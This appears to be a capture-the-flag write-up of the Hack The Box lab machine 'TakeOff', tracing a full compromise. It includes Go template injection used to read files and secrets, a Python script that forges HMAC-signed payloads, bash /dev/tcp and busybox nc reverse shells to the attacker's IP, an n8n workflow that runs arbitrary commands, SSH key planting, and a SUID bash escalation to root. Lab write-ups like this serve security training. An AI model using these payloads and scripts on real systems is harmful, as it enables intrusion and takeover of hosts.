@@ -1,0 +1,708 @@
+---
+title: TakeOff HTB writeup
+description: Writeup for the HTB machine TakeOff
+pubDate: 2026-11-08
+machine: TakeOff
+tags: [HTB,Machine]
+cover: "./images/Takeoff/banner.png"
+coverAlt: "HTB Airways booking application landing page."
+featured: true
+os: Linux
+artwork: takeoff
+displayHeadline: When a booking note becomes a template
+deck: A flight booking form treated my trip notes as a template. I followed the trail from the booking service to an internal workflow server.
+---
+
+**OS:** Linux
+
+TakeOff began with a flight-booking application whose trip notes were evaluated as a server-side template. Reading the application environment exposed secrets that unlocked a signed check-in command and an internal n8n service. From n8n, a writable host-home bind mount led to SSH access as `kpark` and a SUID Bash shell as host root.
+
+## Attack Chain
+
+### Reconnaissance
+
+I scanned all TCP ports. The results exposed SSH on port 22 and an nginx-served HTB Airways application on port 80:
+
+```sh
+┌──(bruh㉿bruh)-[~/Desktop/htb/Takeoff]
+└─$ sudo nmap -Pn -n -sC -sV -v -p- 10.129.56.99 -oA tcp_port_scan --min-rate=4000
+
+< ... SNIP ... >
+ 
+PORT   STATE SERVICE VERSION
+22/tcp open  ssh     OpenSSH 10.0p2 Debian 7+deb13u4 (protocol 2.0)
+80/tcp open  http    nginx
+|_http-title: Book a Seat, See the World - HTB Airways Booking
+| http-methods: 
+|_  Supported Methods: OPTIONS GET
+Service Info: OS: Linux; CPE: cpe:/o:linux:linux_kernel
+
+```
+
+### Booking a ticket
+
+I added `takeoff.htb` to `/etc/hosts`, pointing it at the current target IP, and opened it in Chromium through Burp Suite. The landing page presented the HTB Airways booking application:
+
+![HTB Airways booking application landing page.](<./images/Takeoff/20261101163728.png>)
+
+I registered an account and used it to sign in. The registration screen provided the account-creation form:
+
+![HTB Airways account registration form.](<./images/Takeoff/20261107120647.png>)
+
+After signing in, I reached the dashboard and its flight-search interface:
+
+![Signed-in dashboard with flight search.](<./images/Takeoff/20261107120713.png>)
+
+I searched for a flight using `http://takeoff.htb/search/results?origin=HTB&destination=ATR&date=2026-11-07`. The results page listed the available flight, which I selected:
+
+![Flight search results showing the selected route.](<./images/Takeoff/20261107120756.png>)
+
+After choosing a seat and entering the passenger details, I reached the payment page. The empty saved-card list required me to add a card before continuing:
+
+![Payment page before adding a saved card.](<./images/Takeoff/20261107121027.png>)
+
+The application accepted a card with arbitrary test numbers. The saved card appeared as a payment option, which I selected to confirm the booking:
+
+![Saved test card available for booking payment.](<./images/Takeoff/20261107121136.png>)
+
+The confirmation page showed that the booking had completed successfully:
+
+![Successful flight booking confirmation.](<./images/Takeoff/20261107121145.png>)
+
+I opened `View Trip`. The trip page displayed the flight details and ticket QR code, with controls to add notes, download the ticket, and request a refund:
+
+![Trip details with ticket QR code and notes controls.](<./images/Takeoff/20261107121339.png>)
+
+I downloaded the ticket to inspect the generated document. The ticket view showed the passenger and booking layout, giving me a baseline for testing the notes field:
+
+![Downloaded ticket showing passenger and booking details.](<./images/Takeoff/20261107121720.png>)
+
+### Template injection and file disclosure
+
+The writable notes field fed into the generated ticket, so I tested whether the renderer would interpret template expressions. I began with common probes, including `{{ 7+7}}`, before trying Go template syntax.
+
+The probe `{{ . }}` rendered a struct-like value containing pointer addresses in the ticket. This was consistent with a Go template evaluating its current data context instead of printing my input literally:
+
+![Go template probe rendering struct and pointer values.](<./images/Takeoff/20261107122415.png>)
+
+I then tested the exposed `File` method with `{{ .File "/etc/passwd" }}`. It returned the file contents, including the local accounts `kpark` and `vmiller`:
+
+```c
+root:x:0:0:root:/root:/bin/bash
+daemon:x:1:1:daemon:/usr/sbin:/usr/sbin/nologin
+bin:x:2:2:bin:/bin:/usr/sbin/nologin
+sys:x:3:3:sys:/dev:/usr/sbin/nologin
+sync:x:4:65534:sync:/bin:/bin/sync
+games:x:5:60:games:/usr/games:/usr/sbin/nologin
+man:x:6:12:man:/var/cache/man:/usr/sbin/nologin
+lp:x:7:7:lp:/var/spool/lpd:/usr/sbin/nologin
+mail:x:8:8:mail:/var/mail:/usr/sbin/nologin
+news:x:9:9:news:/var/spool/news:/usr/sbin/nologin
+uucp:x:10:10:uucp:/var/spool/uucp:/usr/sbin/nologin
+proxy:x:13:13:proxy:/bin:/usr/sbin/nologin
+www-data:x:33:33:www-data:/var/www:/usr/sbin/nologin
+backup:x:34:34:backup:/var/backups:/usr/sbin/nologin
+list:x:38:38:Mailing List Manager:/var/list:/usr/sbin/nologin
+irc:x:39:39:ircd:/run/ircd:/usr/sbin/nologin
+_apt:x:42:65534::/nonexistent:/usr/sbin/nologin
+nobody:x:65534:65534:nobody:/nonexistent:/usr/sbin/nologin
+systemd-network:x:998:998:systemd Network Management:/:/usr/sbin/nologin
+systemd-timesync:x:991:991:systemd Time Synchronization:/:/usr/sbin/nologin
+messagebus:x:990:990:System Message Bus:/nonexistent:/usr/sbin/nologin
+sshd:x:989:65534:sshd user:/run/sshd:/usr/sbin/nologin
+kpark:x:1001:1001:Keith Park,,,:/home/kpark:/bin/bash
+vmiller:x:1000:1000::/home/vmiller:/bin/bash
+_laurel:x:988:988::/var/log/laurel:/bin/false
+polkitd:x:987:987:User for polkitd:/:/usr/sbin/nologin
+```
+
+Next, I used the file-read primitive against `/proc/self/environ` to inspect the application process environment. The captured output is line-wrapped; each secret must be recovered in full before reuse:
+
+```c
+LANG=en_US.UTF-8PATH=/usr/local/sbin:/usr/local/bin:/usr/sbin:/usr/binUSER=www-dataLOGNAME=ww
+w-dataHOME=/var/wwwINVOCATION_ID=ff9070771db8436f88df2155386e048cJOURNAL_STREAM=9:12
+216SYSTEMD_EXEC_PID=1769MEMORY_PRESSURE_WATCH=/sys/fs/cgroup/system.slice/htb-air.servi
+ce/memory.pressureMEMORY_PRESSURE_WRITE=c29tZSAyMDAwMDAgMjAwMDAwMAA=TICKET_VA
+LIDATION_TOKEN=JvoSrD6DHjWwuwHMRPhElhOtCVH6h5sWuCjPh0WKmrAWAzYClpm2A1UikQQMfiAR
+N8N_API_KEY=eyJhbGciOiJIUzI1NiIsInR5cCI6IkpXVCJ9.eyJzdWIiOiIwNzU4NzZmZS05ZDVjLTRlYzMtOW
+ZmZS1lMTE1OWJiNzkwZWEiLCJpc3MiOiJuOG4iLCJhdWQiOiJwdWJsaWMtYXBpIiwianRpIjoiYTRhZjI4MD
+QtNjlhYS00NzRkLWEyMTYtMDk5ZTRmZWJkZGJmIiwiaWF0IjoxNzg4MTk1NzEzfQ.RwDUTt7IRDTD9xjc944
+ioBnth2fupQtsimazdzLzAOo
+```
+
+Two values stood out: `TICKET_VALIDATION_TOKEN` and `N8N_API_KEY`. They suggested that ticket validation and an automation service might offer further paths.
+
+### Inspecting check-in
+
+Further file enumeration did not reveal a useful next step, so I returned to the booking workflow. The `/check-in` page accepted my ticket and displayed a successful check-in result:
+
+![Successful ticket check-in result.](<./images/Takeoff/20261107123319.png>)
+
+In Burp Suite, the corresponding POST request to `/api/check-in` and its response exposed the ticket-processing format, including a decoded notification command:
+
+![Burp check-in request and decoded NotifyCmd response.](<./images/Takeoff/20261107123629.png>)
+
+The request submitted `qr_data` and `gate`. The response returned the decoded ticket fields:
+
+```json
+{"decoded":{"PNR":"TKKTXZ","Token":"6f4212c6a8e17d44a2f0a512bcde8c0f","Seat":"1C","Passenger":"test","NotifyCmd":"check-in-notify --pnr TKKTXZ --email test@takeoff.htb"},"departure":"2026-11-07T12:00:00+00:00","flight":"HTB-303 · Atrium Coastliner","passenger":"test","pnr":"TKKTXZ","seat":{"class":"First","row":1,"seat":"1C"},"status":"ok"}
+```
+
+The `NotifyCmd` value contained a notification command. If the server executed this field after validating the ticket, control over its signed contents could lead to command execution. I used Burp Decoder to URL-decode and base64-decode `qr_data`; the view showed binary wrapper data around readable ticket content:
+
+![Burp Decoder showing the decoded ticket wrapper.](<./images/Takeoff/20261107124800.png>)
+
+The decoded data was not plain JSON: it contained a Go gob value named `VerifyTicketAuthenticity`, whose `Data` field held the ticket JSON, followed by a 32-byte digest. Recomputing HMAC-SHA256 over the gob bytes before the digest with the leaked `TICKET_VALIDATION_TOKEN` reproduced the signature. This established the exact signing input and algorithm.
+
+#### Forging a signed check-in payload
+
+HMAC authenticates a message; it does not encrypt it. With the signing secret recovered through SSTI, I could replace `NotifyCmd` and sign the modified message. The booking's `Token` field is distinct from `TICKET_VALIDATION_TOKEN`: the former identifies ticket data, while the latter is the secret used to authenticate the serialized wrapper.
+
+I used `make_payload.py` to build compact ticket JSON, retain the captured gob header, and update the nested length fields. Gob integer encodings can change size as the JSON grows, so the outer message length must account for the encoded lengths themselves. The script appends the HMAC-SHA256 digest, base64-encodes the signed bytes, and URL-encodes the result into `qr_data=...&gate=WEB`.
+
+The full payload generator is included at this point in the chain:
+
+```python
+#!/usr/bin/env python3
+import argparse
+import base64
+import hashlib
+import hmac
+import json
+import os
+from urllib.parse import quote_plus
+
+SAMPLE = (
+    "ThAAHSpnb2IuVmVyaWZ5VGlja2V0QXV0aGVudGljaXR5fwMBARhWZXJpZnlUaWNr"
+    "ZXRBdXRoZW50aWNpdHkB/4AAAQEBBERhdGEBCgAAAP+l/4D/oQH/nXsiUE5SIjoi"
+    "TExaSlRSIiwiVG9rZW4iOiIyOWYxM2E2NjU4MzkyZDE1NmUyMzIyMzA2OGQ1ZDc3"
+    "YiIsIlNlYXQiOiIyNEEiLCJQYXNzZW5nZXIiOiIzMzMiLCJOb3RpZnlDbWQiOiJj"
+    "aGVjay1pbi1ub3RpZnkgLS1wbnIgTExaSlRSIC0tZW1haWwgYWRtaW5AZ21haWwu"
+    "Y29tIn0AYXTPQvD4iz/dsamMpSdcblN2+f9TQ6VPgoCKPz+9E08="
+)
+
+
+def gob_uint(value):
+    """Encode an unsigned integer in Go gob's integer format."""
+    if value < 128:
+        return bytes([value])
+    raw = value.to_bytes((value.bit_length() + 7) // 8, "big")
+    return bytes([256 - len(raw)]) + raw
+
+
+def main():
+    parser = argparse.ArgumentParser(
+        description="Build a signed check-in qr_data form value."
+    )
+    parser.add_argument(
+        "-c", "--command", required=True,
+        help="value to place in the NotifyCmd field",
+    )
+    parser.add_argument(
+        "--pnr", default="XXJUA9",
+        help="value to place in the PNR field (default: XXJUA9)",
+    )
+    parser.add_argument(
+        "--token", default="cb21f4dad9c48c46abf16691a640d5d5",
+        help="value to place in the Token field (default: cb21f4dad9c48c46abf16691a640d5d5)",
+    )
+    args = parser.parse_args()
+
+    key = os.environ.get("TICKET_VALIDATION_TOKEN")
+    if not key:
+        parser.error("set TICKET_VALIDATION_TOKEN in the environment")
+
+    original = base64.b64decode(SAMPLE)
+    payload = {
+        "PNR": args.pnr,
+        "Token": args.token,
+        "Seat": "1D",
+        "Passenger": "aaa",
+        "NotifyCmd": args.command,
+    }
+    data = json.dumps(payload, separators=(",", ":")).encode()
+
+    json_start = original.index(b'{"PNR"')
+    prefix = bytearray(original[:json_start])
+
+    data_length = gob_uint(len(data))
+    field_length = gob_uint(len(data) + 4)
+    message_length = (
+        2 + len(field_length) + 1 + len(data_length) + len(data) + 1
+    )
+
+    # The wrapper contains the outer message length, field length, and data length.
+    for marker, length in (
+        (b"\xff\xa5", message_length),
+        (b"\xff\xa1", len(data) + 4),
+        (b"\xff\x9d", len(data)),
+    ):
+        pos = prefix.rfind(marker)
+        if pos < 0:
+            raise ValueError(f"could not find gob length marker {marker.hex()}")
+        prefix[pos:pos + len(marker)] = gob_uint(length)
+
+    unsigned = bytes(prefix) + data + b"\x00"
+    signature = hmac.new(
+        key.encode(), unsigned, hashlib.sha256
+    ).digest()
+    qr_data = base64.b64encode(unsigned + signature).decode()
+
+    print("qr_data=" + quote_plus(qr_data) + "&gate=WEB")
+
+
+if __name__ == "__main__":
+    main()
+```
+
+Before invoking it, I set `TICKET_VALIDATION_TOKEN` locally to the complete recovered value. The following usage example shows the required environment variable; `provided-validation-token` is a placeholder for that secret.
+
+```sh
+export TICKET_VALIDATION_TOKEN='provided-validation-token'
+./make_payload.py -c 'check-in-notify --pnr DRTW5R --email admin@gmail.com'
+```
+
+The `--pnr` and `--token` options select the booking values; their defaults are `XXJUA9` and `cb21f4dad9c48c46abf16691a640d5d5`. The supplied script fixes `Seat` and `Passenger` to `1D` and `aaa`. I generated the reverse-shell payload with the captured invocation below:
+
+```sh
+┌──(bruh㉿bruh)-[~/Desktop/htb/Takeoff]
+└─$ python3 make_payload.py --pnr "XXJUA9" --token "cb21f4dad9c48c46abf16691a640d5d5"  -c "bash -c 'bash -i >& /dev/tcp/10.10.16.11/4444 0>&1'"
+qr_data=ThAAHSpnb2IuVmVyaWZ5VGlja2V0QXV0aGVudGljaXR5fwMBARhWZXJpZnlUaWNrZXRBdXRoZW50aWNpdHkB%2F4AAAQEBBERhdGEBCgAAAP%2Bj%2F4D%2FnwH%2Fm3siUE5SIjoiWFhKVUE5IiwiVG9rZW4iOiJjYjIxZjRkYWQ5YzQ4YzQ2YWJmMTY2OTFhNjQwZDVkNSIsIlNlYXQiOiIxRCIsIlBhc3NlbmdlciI6ImFhYSIsIk5vdGlmeUNtZCI6ImJhc2ggLWMgJ2Jhc2ggLWkgPiYgL2Rldi90Y3AvMTAuMTAuMTYuMTEvNDQ0NCAwPiYxJyJ9AK7lPkOHubt9eyJ0WbJLhzKHqyPvX4RwUFiT2%2BWtZ2V%2F&gate=WEB
+```
+
+I started a Penelope listener on the port used by the payload:
+
+```sh
+┌──(bruh㉿bruh)-[~/Desktop/htb/Takeoff]
+└─$ penelope -p 4444
+```
+
+I replaced the form body of the captured `/api/check-in` POST request with the generated payload in Burp Suite. Submitting the request triggered a reverse shell:
+
+```sh
+[+] Got reverse shell from takeoff.htb~10.129.66.255-Linux-x86_64 😍 Assigned SessionID <1> 
+
+...
+
+www-data@takeoff:/opt/htb-airways/booking$ id
+uid=33(www-data) gid=33(www-data) groups=33(www-data)
+
+www-data@takeoff:/opt/htb-airways/booking$ whoami
+www-data
+```
+
+The `id` and `whoami` results confirmed a foothold as `www-data` in the booking application directory.
+
+### Forwarding the internal n8n service
+
+Local enumeration revealed a web service on port `5678`. It turned out to be n8n, giving the recovered API key a clear use. I used Chisel reverse forwarding to expose the service on my attack host at `127.0.0.1:5678`.
+
+First, I uploaded Chisel through Penelope:
+
+```sh
+www-data@takeoff:/opt/htb-airways/booking$ cd /tmp
+www-data@takeoff:/tmp$
+[!] Session detached ⇲
+
+(Penelope)─(Session [1])> upload ~/proxytools/chisel
+[+] Upload OK /tmp/chisel-olxTityF
+```
+
+On the attack host, I started a Chisel server with reverse tunnelling enabled:
+
+```sh
+┌──(bruh㉿bruh)-[~/Desktop/htb/Takeoff]
+└─$ chisel server --reverse --port 1234 
+2026/11/07 21:48:33 server: Reverse tunnelling enabled
+2026/11/07 21:48:33 server: Fingerprint skhjyo70gfyerP32Gwm4WK5fSg9avvd7r7VL/7M+nuw=
+2026/11/07 21:48:33 server: Listening on http://0.0.0.0:1234
+```
+
+From the target, I connected back and requested a reverse forward to its loopback service on port `5678`:
+
+```sh
+www-data@takeoff:/tmp$ chmod +x chisel-olxTityF 
+www-data@takeoff:/tmp$ ./chisel-olxTityF client 10.10.16.11:1234 R:5678:127.0.0.1:5678
+2026/11/07 06:49:13 client: Connecting to ws://10.10.16.11:1234
+2026/11/07 06:49:13 client: Connected (Latency 10.906145ms)
+```
+
+Opening `127.0.0.1:5678` reached the n8n sign-in page, confirming that the tunnel exposed the intended service:
+
+![Internal n8n sign-in page reached through Chisel.](<./images/Takeoff/20261107215507.png>)
+
+Default credential attempts failed, so I switched to the leaked API key. Browser login and REST API authentication provided separate ways to access the service.
+
+#### Authenticating to the n8n API
+
+I set `N8N_API_KEY` locally to the complete recovered key and sent it in the `X-N8N-API-KEY` header:
+
+```bash
+curl -sS -i \
+  -H "X-N8N-API-KEY: ${N8N_API_KEY}" \
+  'http://127.0.0.1:5678/api/v1/workflows?limit=1'
+```
+
+The response was `HTTP/1.1 200 OK` with workflow JSON, confirming that the key authenticated successfully.
+
+#### Creating a command workflow
+
+I submitted this definition to `POST /api/v1/workflows` to create `HTTP Command Runner`. Its Webhook node accepts POST requests at `takeoff-command`; the Execute Command node evaluates `={{$json.body.command}}` and executes that value as an operating-system command. The webhook returns the last node's output to the caller.
+
+```json
+{
+  "name": "HTTP Command Runner",
+  "nodes": [
+    {
+      "parameters": {
+        "path": "takeoff-command",
+        "httpMethod": "POST",
+        "responseMode": "lastNode",
+        "options": {}
+      },
+      "id": "webhookTrigger",
+      "name": "HTTP Command Parser",
+      "type": "n8n-nodes-base.webhook",
+      "typeVersion": 1,
+      "position": [240, 300]
+    },
+    {
+      "parameters": {
+        "command": "={{$json.body.command}}"
+      },
+      "id": "executeCommand",
+      "name": "Execute Command",
+      "type": "n8n-nodes-base.executeCommand",
+      "typeVersion": 1,
+      "position": [480, 300]
+    }
+  ],
+  "connections": {
+    "HTTP Command Parser": {
+      "main": [
+        [
+          {
+            "node": "Execute Command",
+            "type": "main",
+            "index": 0
+          }
+        ]
+      ]
+    }
+  },
+  "settings": {}
+}
+```
+
+The created workflow had ID `gA1SJFOwySI61Az1`. It needed to be active for the production URL, `POST /webhook/takeoff-command`, to accept requests. Sending `{"command":"id"}` to the webhook invoked the Execute Command node. This webhook did not require the API key; the key was used to manage the workflow through the API.
+
+#### A semi-interactive command client
+
+I used `n8n_shell.py` to send one command per HTTP request and print the returned `stdout`, `stderr`, and `exitCode`. Each command runs separately, so directory changes and exported variables do not persist between prompts.
+
+```python
+#!/usr/bin/env python3
+"""Semi-interactive command client for the Takeoff n8n webhook."""
+
+import argparse
+import json
+import readline
+import sys
+from urllib.error import HTTPError, URLError
+from urllib.request import Request, urlopen
+
+
+DEFAULT_URL = "http://127.0.0.1:5678/webhook/takeoff-command"
+
+
+def run_command(url: str, command: str) -> None:
+    body = json.dumps({"command": command}).encode()
+    request = Request(
+        url,
+        data=body,
+        headers={"Content-Type": "application/json"},
+        method="POST",
+    )
+
+    try:
+        with urlopen(request, timeout=60) as response:
+            result = json.loads(response.read())
+    except HTTPError as error:
+        detail = error.read().decode(errors="replace").strip()
+        print(f"HTTP {error.code}: {detail or error.reason}", file=sys.stderr)
+        return
+    except (URLError, TimeoutError) as error:
+        print(f"Request failed: {error}", file=sys.stderr)
+        return
+    except json.JSONDecodeError as error:
+        print(f"Invalid JSON response: {error}", file=sys.stderr)
+        return
+
+    stdout = result.get("stdout", "")
+    stderr = result.get("stderr", "")
+    if stdout:
+        print(stdout, end="" if stdout.endswith("\n") else "\n")
+    if stderr:
+        print(stderr, end="" if stderr.endswith("\n") else "\n", file=sys.stderr)
+    if "exitCode" in result:
+        print(f"[exit {result['exitCode']}]")
+    elif "message" in result:
+        print(result["message"], file=sys.stderr)
+
+
+def main() -> int:
+    parser = argparse.ArgumentParser(description=__doc__)
+    parser.add_argument("--url", default=DEFAULT_URL, help="n8n webhook URL")
+    args = parser.parse_args()
+
+    print("Enter commands; use 'exit' or Ctrl-D to quit. Each command runs separately.")
+    while True:
+        try:
+            command = input("n8n$ ")
+        except EOFError:
+            print()
+            break
+        except KeyboardInterrupt:
+            print()
+            continue
+
+        if command.strip().lower() in {"exit", "quit"}:
+            break
+        if command.strip():
+            run_command(args.url, command)
+
+    return 0
+
+
+if __name__ == "__main__":
+    raise SystemExit(main())
+```
+
+After starting the client with `python3 n8n_shell.py`, I checked where the commands were running:
+
+```text
+n8n$ id
+uid=0(root) gid=0(root) groups=0(root)
+[exit 0]
+
+n8n$ whoami
+root
+[exit 0]
+
+n8n$ ls -la /
+total 68
+drwxr-xr-x    1 root root 4096 Jun 18 12:01 .
+drwxr-xr-x    1 root root 4096 Jun 18 12:01 ..
+-rwxr-xr-x    1 root root    0 Jun 18 12:01 .dockerenv
+drwxr-xr-x    2 root root 4096 May 22 07:35 app
+...
+-rwxr-xr-x    1 root root  386 Jun 18 10:00 docker-entrypoint.sh
+...
+[exit 0]
+
+n8n$ test -f /.dockerenv && echo 'docker marker: /.dockerenv present'
+docker marker: /.dockerenv present
+[exit 0]
+
+n8n$ cat /proc/1/cgroup
+0::/
+[exit 0]
+```
+
+The `id` and `whoami` output showed UID 0 inside the n8n container. The Docker marker and entrypoint file supported the container context; the cgroup output alone would not establish it. This was container root access, with host access still to be established.
+
+### Reaching the host as kpark through a bind mount
+
+I enumerated `/root` through the client. Its ownership by UID `1001`, together with familiar home-directory files, suggested that it might be mounted from a host user's home:
+
+```sh
+┌──(bruh㉿bruh)-[~/Desktop/htb/Takeoff]
+└─$ python3 n8n_shell.py 
+Enter commands; use 'exit' or Ctrl-D to quit. Each command runs separately.
+
+n8n$ ls -la /root
+total 1304
+drwx------    5 1001     1001          4096 Nov  5 06:25 .
+drwxr-xr-x    1 root     root          4096 Jun 18 12:01 ..
+lrwxrwxrwx    1 1001     1001             9 Apr 23  2026 .ash_history -> /dev/null
+lrwxrwxrwx    1 root     root             9 Sep 11 11:43 .bash_history -> /dev/null
+-rw-r--r--    1 1001     1001           220 Apr 20  2026 .bash_logout
+-rw-r--r--    1 1001     1001          3526 Apr 20  2026 .bashrc
+drwxr-xr-x    3 1001     1001          4096 Apr 23  2026 .cache
+drwxr-xr-x    4 root     root          4096 Nov  5 03:00 .n8n
+-rw-r--r--    1 1001     1001           807 Apr 20  2026 .profile
+-rw-r-----    1 root     1001            33 Nov  5 03:00 user.txt
+[exit 0]
+```
+
+The presence of `user.txt` strengthened the home-directory hypothesis. I read the user flag through the mounted path:
+
+```sh
+n8n$ cat /root/user.txt
+<REDACTED>
+[exit 0]
+```
+
+I wanted a persistent shell for further enumeration. The available shell did not support my earlier `/dev/tcp` approach, and Perl was unavailable. `/dev/tcp` is a shell feature rather than a normal device file, so its absence alone would not rule out a Bash reverse shell. BusyBox provided an `nc` implementation that accepted `-e`, which worked here:
+
+```sh
+n8n$ busybox  nc 10.10.17.196 4444 -e sh 
+```
+
+Penelope received the connection from the container:
+
+```sh
+[+] Got reverse shell from f1bfbbddcdd4~10.129.250.248-Linux-x86_64 😍 Assigned SessionID <8>
+```
+
+From the new shell, I inspected `/proc/self/mountinfo` to confirm what was mounted at `/root`:
+
+```sh
+cat /proc/self/mountinfo | grep -E ' /root( |/)'
+
+311 293 8:4 /home/kpark /root rw,relatime - ext4 /dev/sda4 rw,errors=remount-ro
+```
+
+The entry confirmed that host `/home/kpark` was exposed at `/root` inside the container with read/write access. Changes through that path affected the host user’s home directory. I checked the UID and GID maps next:
+
+```sh
+cat /proc/self/uid_map
+
+0          0 4294967295
+
+cat /proc/self/gid_map
+
+0          0 4294967295
+```
+
+The maps showed identity mappings: container UID and GID 0 mapped to host UID and GID 0. Together with the writable bind mount and the ability to change file ownership, this let container root manipulate host files in `kpark`'s home.
+
+Since SSH was exposed, I could install a public key in the mounted home directory and connect as `kpark`. I generated an Ed25519 key pair locally and saved it to `kparks_id_rsa`, the key type in the transcript is Ed25519:
+
+```sh
+┌──(bruh㉿bruh)-[~/Desktop/htb/Takeoff]
+└─$ ssh-keygen -t ed25519
+
+Generating public/private ed25519 key pair.
+Enter file in which to save the key (/home/bruh/.ssh/id_ed25519): kparks_id_rsa
+Enter passphrase for "kparks_id_rsa" (empty for no passphrase):                                               
+Enter same passphrase again:
+Your identification has been saved in kparks_id_rsa
+Your public key has been saved in kparks_id_rsa.pub
+The key fingerprint is:
+SHA256:LoEMe9bI6Fx7hbD8RIG4NGGhTLhA3tFTjw90FTMcHr8 bruh@bruh                                                  
+The key's randomart image is:
++--[ED25519 256]--+
+|oo+=..oo .oBo    |
+|*o= oo..+ ..=    |
+|o=.+. oo . . .   |
+|. .B B .o     .  |
+|  o @ = S.   E   |
+| o + + +         |
+|  o . + .        |
+|     . .         |
+|                 |
++----[SHA256]-----+ 
+```
+
+From `/root` inside the container, I created `.ssh`, restricted its permissions, and assigned it to UID/GID `1001` so the host would see it as belonging to `kpark`:
+
+```sh
+mkdir .ssh
+chmod 700 .ssh
+chown 1001:1001 /root/.ssh
+```
+
+I wrote the public key to `authorized_keys`, then set its permissions and ownership. The captured `>` command replaces the file contents; here it installed my key:
+
+```sh
+echo 'ssh-ed25519 AAAAC3NzaC1lZDI1NTE5AAAAIHj/n0kvjKkRkY73eS3BoA00x6dwetjOw07sNCcjDWWa bruh@bruh' > /root/.ssh/authorized_keys
+chmod 600 /root/.ssh/authorized_keys
+chown 1001:1001 /root/.ssh/authorized_keys
+```
+
+With the key in place, I connected to the host as `kpark`:
+
+```sh
+┌──(bruh㉿bruh)-[~/Desktop/htb/Takeoff]
+└─$ ssh kpark@takeoff.htb -i kparks_id_rsa 
+
+kpark@takeoff:~$ id
+wuid=1001(kpark) gid=1001(kpark) groups=1001(kpark)
+kpark@takeoff:~$ whoami
+kpark
+```
+
+The successful SSH session established direct host access as `kpark`.
+
+### Escalating to host root with SUID Bash
+
+The same writable mount also let container root change ownership and permissions on files in the host home directory. I used this to create a root-owned SUID copy of the host's Bash binary. Running it with `-p` would preserve its effective UID.
+
+First, from the host SSH session, I copied `/bin/bash` into `kpark`'s home directory:
+
+```sh
+kpark@takeoff:~$ cp /bin/bash .
+kpark@takeoff:~$ ls -la
+total 2096
+drwx------ 5 kpark kpark    4096 Nov  4 21:45 .
+drwxr-xr-x 4 root  root     4096 Jun  3 10:28 ..
+lrwxrwxrwx 1 kpark kpark       9 Apr 23  2026 .ash_history -> /dev/null
+-rwxr-xr-x 1 kpark kpark 1298416 Nov  4 21:45 bash
+lrwxrwxrwx 1 root  root        9 Sep 11 05:43 .bash_history -> /dev/null
+-rw-r--r-- 1 kpark kpark     220 Apr 20  2026 .bash_logout
+-rw-r--r-- 1 kpark kpark    3526 Apr 20  2026 .bashrc
+drwxr-xr-x 3 kpark kpark    4096 Apr 23  2026 .cache
+drwxr-xr-x 4 root  root     4096 Nov  4 20:00 .n8n
+-rw-r--r-- 1 kpark kpark     807 Apr 20  2026 .profile
+drwx------ 2 kpark kpark    4096 Nov  4 21:34 .ssh
+-rw-r----- 1 root  kpark      33 Nov  4 20:00 user.txt
+```
+
+From the container shell, I changed the same file through `/root/bash`, assigning root ownership and the SUID bit:
+
+```sh
+chown root:root /root/bash
+chmod u+s /root/bash
+```
+
+Back in the host SSH session, I executed the copied Bash binary with `-p`:
+
+```sh
+kpark@takeoff:~$ ./bash -p
+bash-5.2# id
+uid=1001(kpark) gid=1001(kpark) euid=0(root) groups=1001(kpark)
+bash-5.2# whoami
+root
+```
+
+The resulting shell retained real UID `1001` while gaining effective UID `0`. The `whoami` result confirmed root, and I could read the host flag at `/root/root.txt`:
+
+```sh
+bash-5.2# cd /root
+bash-5.2# ls -la
+total 36
+drwx------  4 root root 4096 Nov  4 20:00 .
+drwxr-xr-x 18 root root 4096 Oct 27 04:33 ..
+lrwxrwxrwx  1 root root    9 Sep 11 05:43 .bash_history -> /dev/null
+-rw-r--r--  1 root root  651 Apr 20  2026 .bashrc
+-rw-------  1 root root   20 Jun  3 10:38 .lesshst
+-rw-r--r--  1 root root  132 Jan  2  2026 .profile
+-rw-r-----  1 root root   33 Nov  4 20:00 root.txt
+drwx------  2 root root 4096 Apr 23  2026 .ssh
+drwxr-xr-x  2 root root 4096 Apr 23  2026 .vim
+-rw-r--r--  1 root root  177 Sep 11 05:41 .wget-hsts
+bash-5.2# cat root.txt 
+<REDACTED>
+```
+
+#### Attack-path summary
+
+| Stage            | Result                                                                                                                                             |
+| ---------------- | -------------------------------------------------------------------------------------------------------------------------------------------------- |
+| Discovery        | HTB Airways booking app on nginx; writable ticket notes exposed Go template evaluation and file reads.                                             |
+| Initial shell    | Leaked ticket HMAC key used to forge `NotifyCmd` in `/api/check-in`, yielding a reverse shell as `www-data`.                                       |
+| Container access | Leaked n8n API key exposed the internal service; a command workflow ran as root inside the n8n container.                                          |
+| Host user        | The container's `/root` bind mount mapped to `/home/kpark`; adding an SSH key there gave a host shell as `kpark`.                                  |
+| Host root        | Used container root to set ownership and SUID on Bash in the mounted home, then ran it with `-p` as `kpark` to obtain effective UID 0 on the host. |
+
